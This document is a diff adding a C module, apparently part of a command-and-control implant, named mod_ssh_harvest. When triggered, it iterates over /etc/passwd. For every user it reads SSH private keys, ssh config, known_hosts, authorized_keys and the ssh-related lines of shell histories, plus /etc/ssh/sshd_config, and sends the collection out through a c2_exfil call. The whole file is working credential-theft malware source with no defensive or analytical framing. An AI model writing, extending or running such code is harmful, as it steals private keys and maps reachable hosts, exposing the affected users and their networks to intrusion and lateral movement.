@@ -1,0 +1,350 @@
+#include "mod_ssh_harvest.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+int mod_ssh_harvest_init(void)    { return 0; }
+void mod_ssh_harvest_cleanup(void) {}
+
+#ifndef _WIN32
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <dirent.h>
+#include <sys/stat.h>
+#include <sys/types.h>
+#include <stdarg.h>
+
+/* ── simple growable buffer ─────────────────────────────────────── */
+typedef struct { char *d; int l, c; } sbuf;
+static void sb_init(sbuf *b) { b->d = NULL; b->l = 0; b->c = 0; }
+static void sb_free(sbuf *b) { free(b->d); sb_init(b); }
+static void sb_cat(sbuf *b, const char *s, int n) {
+    if (n <= 0) return;
+    if (b->l + n + 1 > b->c) {
+        int nc = b->c ? b->c * 2 : 4096;
+        while (nc < b->l + n + 1) nc *= 2;
+        char *nd = realloc(b->d, nc);
+        if (!nd) return;
+        b->d = nd; b->c = nc;
+    }
+    memcpy(b->d + b->l, s, n);
+    b->l += n;
+    b->d[b->l] = '\0';
+}
+static void sb_str(sbuf *b, const char *s) { if (s) sb_cat(b, s, (int)strlen(s)); }
+static void sb_fmt(sbuf *b, const char *fmt, ...) {
+    char tmp[2048]; va_list ap; va_start(ap, fmt);
+    int n = vsnprintf(tmp, sizeof(tmp), fmt, ap); va_end(ap);
+    if (n > 0) sb_cat(b, tmp, n < (int)sizeof(tmp) ? n : (int)sizeof(tmp) - 1);
+}
+
+/* ── file helpers ───────────────────────────────────────────────── */
+#define SSH_MAX_FILE (512 * 1024)
+
+static char *read_file_lim(const char *path, long *out_sz) {
+    FILE *f = fopen(path, "r");
+    if (!f) return NULL;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    if (sz <= 0 || sz > SSH_MAX_FILE) { fclose(f); return NULL; }
+    rewind(f);
+    char *buf = malloc(sz + 1);
+    if (!buf) { fclose(f); return NULL; }
+    long rd = (long)fread(buf, 1, sz, f);
+    buf[rd] = '\0';
+    fclose(f);
+    if (out_sz) *out_sz = rd;
+    return buf;
+}
+
+static int is_dir(const char *p) {
+    struct stat st;
+    return stat(p, &st) == 0 && S_ISDIR(st.st_mode);
+}
+
+static int is_reg(const char *p) {
+    struct stat st;
+    return stat(p, &st) == 0 && S_ISREG(st.st_mode);
+}
+
+/* ── private key detection ──────────────────────────────────────── */
+static int looks_like_privkey(const char *name, const char *data) {
+    /* name-based: starts with id_ and not .pub */
+    size_t nlen = strlen(name);
+    if (strncmp(name, "id_", 3) == 0 &&
+        !(nlen > 4 && strcmp(name + nlen - 4, ".pub") == 0))
+        return 1;
+    /* content-based: PEM or OpenSSH key header */
+    if (data && (strstr(data, "-----BEGIN") && strstr(data, "PRIVATE KEY")))
+        return 1;
+    return 0;
+}
+
+/* ── known_hosts parser — extract unique hostnames ──────────────── */
+static void parse_known_hosts(const char *data, sbuf *out) {
+    if (!data) return;
+    /* Track seen hosts to deduplicate (simple linear scan, good enough) */
+    char seen[64][128];
+    int seen_n = 0;
+
+    const char *p = data;
+    while (*p) {
+        /* skip comments and blank lines */
+        while (*p == '\n') p++;
+        if (*p == '#' || *p == '\0') { while (*p && *p != '\n') p++; continue; }
+
+        /* first field is "hostname[,ip,...]" or "@cert-authority hostname" or hashed */
+        if (*p == '@') { while (*p && *p != '\n') p++; continue; } /* cert lines */
+        if (*p == '|') { while (*p && *p != '\n') p++; p++; continue; } /* hashed */
+
+        /* extract the hostname field (up to first space) */
+        char hosts[256] = {0};
+        int i = 0;
+        while (*p && *p != ' ' && *p != '\t' && *p != '\n' && i < 255)
+            hosts[i++] = *p++;
+        hosts[i] = '\0';
+        while (*p && *p != '\n') p++;
+
+        /* split by comma, emit each token */
+        char *tok, *rest = hosts;
+        while ((tok = strtok_r(rest, ",", &rest)) != NULL) {
+            /* skip if port-qualified [host]:port form — strip port bracket */
+            char host[128] = {0};
+            if (tok[0] == '[') {
+                char *end = strchr(tok + 1, ']');
+                if (end) { int hl = (int)(end - tok - 1); if (hl > 0 && hl < 127) { memcpy(host, tok + 1, hl); host[hl] = '\0'; } }
+            } else {
+                strncpy(host, tok, 127);
+            }
+            if (!host[0]) continue;
+
+            /* deduplicate */
+            int dup = 0;
+            for (int j = 0; j < seen_n; j++)
+                if (strcmp(seen[j], host) == 0) { dup = 1; break; }
+            if (!dup) {
+                sb_fmt(out, "  %s\n", host);
+                if (seen_n < 64) strncpy(seen[seen_n++], host, 127);
+            }
+        }
+    }
+}
+
+/* ── ~/.ssh/config parser — extract Host blocks ─────────────────── */
+static void parse_ssh_config(const char *data, sbuf *out) {
+    if (!data) return;
+    const char *p = data;
+    char line[512];
+
+    while (*p) {
+        /* read a line */
+        int i = 0;
+        while (*p && *p != '\n' && i < 511) line[i++] = *p++;
+        if (*p == '\n') p++;
+        line[i] = '\0';
+
+        /* skip comments and blank */
+        char *s = line;
+        while (*s == ' ' || *s == '\t') s++;
+        if (!*s || *s == '#') continue;
+
+        sb_fmt(out, "  %s\n", s);
+    }
+}
+
+/* ── shell history filter — lines with ssh/scp/rsync ───────────── */
+static void filter_history(const char *path, sbuf *out) {
+    long sz;
+    char *data = read_file_lim(path, &sz);
+    if (!data) return;
+
+    const char *p = data;
+    int added = 0;
+    while (*p) {
+        const char *ls = p;
+        while (*p && *p != '\n') p++;
+        int len = (int)(p - ls);
+        if (*p == '\n') p++;
+        if (len <= 0 || len > 400) continue;
+
+        /* check if line contains an SSH-family command */
+        char tmp[401];
+        memcpy(tmp, ls, len); tmp[len] = '\0';
+        char *t = tmp;
+        while (*t == ' ' || *t == '\t') t++;
+        if (strncmp(t, "ssh ", 4) == 0 || strncmp(t, "scp ", 4) == 0 ||
+            strncmp(t, "rsync ", 6) == 0 || strncmp(t, "sftp ", 5) == 0 ||
+            strncmp(t, "ssh-", 4) == 0) {
+            sb_fmt(out, "  %s\n", t);
+            added++;
+        }
+    }
+    free(data);
+    (void)added;
+}
+
+/* ── per-user harvest ───────────────────────────────────────────── */
+static void harvest_user(const char *user, const char *home, sbuf *out) {
+    char ssh_dir[512];
+    snprintf(ssh_dir, sizeof(ssh_dir), "%s/.ssh", home);
+    if (!is_dir(ssh_dir)) return;
+
+    sb_fmt(out, "\n=== USER: %s (%s) ===\n", user, home);
+
+    /* --- private keys ------------------------------------------- */
+    DIR *d = opendir(ssh_dir);
+    if (d) {
+        struct dirent *ent;
+        int keys_found = 0;
+        while ((ent = readdir(d)) != NULL) {
+            if (ent->d_name[0] == '.') continue;
+            char fp[600];
+            snprintf(fp, sizeof(fp), "%s/%s", ssh_dir, ent->d_name);
+            if (!is_reg(fp)) continue;
+
+            long sz;
+            char *data = read_file_lim(fp, &sz);
+            if (!data) continue;
+
+            if (looks_like_privkey(ent->d_name, data)) {
+                if (!keys_found) sb_str(out, "\n-- PRIVATE KEYS --\n");
+                sb_fmt(out, "\n[%s]\n", ent->d_name);
+                sb_cat(out, data, (int)sz);
+                if (data[sz - 1] != '\n') sb_str(out, "\n");
+                keys_found++;
+            }
+            free(data);
+        }
+        closedir(d);
+    }
+
+    /* --- ssh config --------------------------------------------- */
+    char cfg_path[600];
+    snprintf(cfg_path, sizeof(cfg_path), "%s/.ssh/config", home);
+    if (is_reg(cfg_path)) {
+        long sz;
+        char *data = read_file_lim(cfg_path, &sz);
+        if (data) {
+            sb_str(out, "\n-- SSH CONFIG --\n");
+            parse_ssh_config(data, out);
+            free(data);
+        }
+    }
+
+    /* --- known_hosts -------------------------------------------- */
+    char kh_path[600];
+    snprintf(kh_path, sizeof(kh_path), "%s/.ssh/known_hosts", home);
+    if (is_reg(kh_path)) {
+        long sz;
+        char *data = read_file_lim(kh_path, &sz);
+        if (data) {
+            sb_str(out, "\n-- KNOWN HOSTS --\n");
+            parse_known_hosts(data, out);
+            free(data);
+        }
+    }
+
+    /* --- authorized_keys --------------------------------------- */
+    char ak_path[600];
+    snprintf(ak_path, sizeof(ak_path), "%s/.ssh/authorized_keys", home);
+    if (is_reg(ak_path)) {
+        long sz;
+        char *data = read_file_lim(ak_path, &sz);
+        if (data) {
+            sb_str(out, "\n-- AUTHORIZED KEYS --\n");
+            sb_cat(out, data, (int)sz);
+            if (data[sz - 1] != '\n') sb_str(out, "\n");
+            free(data);
+        }
+    }
+
+    /* --- shell history ----------------------------------------- */
+    int hist_hdr = 0;
+    const char *hist_files[] = { ".bash_history", ".zsh_history", ".sh_history", NULL };
+    for (int i = 0; hist_files[i]; i++) {
+        char hp[600];
+        snprintf(hp, sizeof(hp), "%s/%s", home, hist_files[i]);
+        if (!is_reg(hp)) continue;
+        if (!hist_hdr) { sb_str(out, "\n-- SHELL HISTORY (ssh/scp/rsync) --\n"); hist_hdr = 1; }
+        sb_fmt(out, "[%s]\n", hist_files[i]);
+        filter_history(hp, out);
+    }
+}
+
+/* ── /etc/ssh/sshd_config ────────────────────────────────────────── */
+static void harvest_sshd_config(sbuf *out) {
+    long sz;
+    char *data = read_file_lim("/etc/ssh/sshd_config", &sz);
+    if (!data) return;
+    sb_str(out, "\n=== /etc/ssh/sshd_config ===\n");
+    /* only emit non-comment, non-blank lines */
+    const char *p = data;
+    char line[512];
+    while (*p) {
+        int i = 0;
+        while (*p && *p != '\n' && i < 511) line[i++] = *p++;
+        if (*p == '\n') p++;
+        line[i] = '\0';
+        char *s = line;
+        while (*s == ' ' || *s == '\t') s++;
+        if (!*s || *s == '#') continue;
+        sb_fmt(out, "  %s\n", s);
+    }
+    free(data);
+}
+
+/* ── /etc/passwd iteration ──────────────────────────────────────── */
+static void iter_users(sbuf *out) {
+    FILE *f = fopen("/etc/passwd", "r");
+    if (!f) return;
+    char line[1024];
+    while (fgets(line, sizeof(line), f)) {
+        /* user:x:uid:gid:comment:home:shell — need fields 0 and 5 */
+        char user[64] = {0}, home[512] = {0};
+        const char *p = line;
+        char *dst = user; int field = 0, i = 0, dsz = (int)sizeof(user);
+        while (*p) {
+            if (*p == ':' || *p == '\n' || *p == '\0') {
+                if (field == 0) { user[i < dsz - 1 ? i : dsz - 1] = '\0'; dst = home; i = 0; dsz = (int)sizeof(home); }
+                else if (field == 5) { home[i < dsz - 1 ? i : dsz - 1] = '\0'; break; }
+                else { i = 0; }
+                if (*p == '\n' || *p == '\0') break;
+                field++;
+            } else {
+                if (i < dsz - 1) dst[i++] = *p;
+            }
+            p++;
+        }
+        if (home[0] == '/') harvest_user(user, home, out);
+    }
+    fclose(f);
+}
+
+#endif /* !_WIN32 */
+
+int mod_ssh_harvest_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
+
+int mod_ssh_harvest_trigger(const char *host, int port) {
+    (void)host; (void)port;
+#ifndef _WIN32
+    sbuf out;
+    sb_init(&out);
+    sb_str(&out, "=== SSH HARVEST ===\n");
+
+    iter_users(&out);
+    harvest_sshd_config(&out);
+
+    if (out.l > 0)
+        c2_exfil("SSH_HARVEST", out.d, out.l);
+    else
+        c2_exfil("SSH_HARVEST", "[-] nothing found\n", 18);
+
+    sb_free(&out);
+#endif
+    return 0;
+}
